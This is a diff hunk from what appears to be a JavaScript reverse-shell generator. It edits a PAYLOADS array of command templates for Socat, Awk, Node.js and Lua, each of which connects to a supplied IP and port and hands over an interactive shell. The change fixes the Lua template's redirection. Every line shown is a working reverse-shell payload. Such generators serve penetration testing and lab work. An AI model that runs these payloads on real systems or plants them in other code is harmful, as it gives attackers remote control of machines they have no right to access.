@@ -17,7 +17,7 @@ const PAYLOADS = [
   { name: 'Socat', tags: ['Linux', 'Mac'], command_template: 'socat exec:\'${shell} -i\',pty,stderr,setsid,sigint,sane tcp:${ip}:${port}' },
   { name: 'Awk', tags: ['Linux', 'Mac'], command_template: 'awk \'BEGIN{s="/inet/tcp/0/${ip}/${port";for(;s|&getline c;close(c))while(c|getline)print|&s;close(s)}\'' },
   { name: 'Node.js', tags: ['Linux', 'Mac', 'Windows'], command_template: "node -e 'require(\"net\").connect(${port},\"${ip}\",function(){require(\"child_process\").spawn(\"${shell}\",[\"-i\"],{stdio:[this,this,this]})})'" },
-  { name: 'Lua', tags: ['Linux', 'Mac'], command_template: "lua5.3 -e 'local s=require(\"socket\");local t=s.tcp();t:connect(\"${ip}\",${port});os.execute(\"${shell} -i >&"..t:getfd()..\" 2>&"..t:getfd()..\" <&"..t:getfd().."\")'" },
+  { name: 'Lua', tags: ['Linux', 'Mac'], command_template: "lua5.3 -e 'local s=require(\"socket\");local t=s.tcp();t:connect(\"${ip}\",${port});os.execute(\"${shell} -i <&\"..t:getfd()..\" >&\"..t:getfd()..\" 2>&\"..t:getfd())'" },
 ];
 
 function tagClass(tag) {
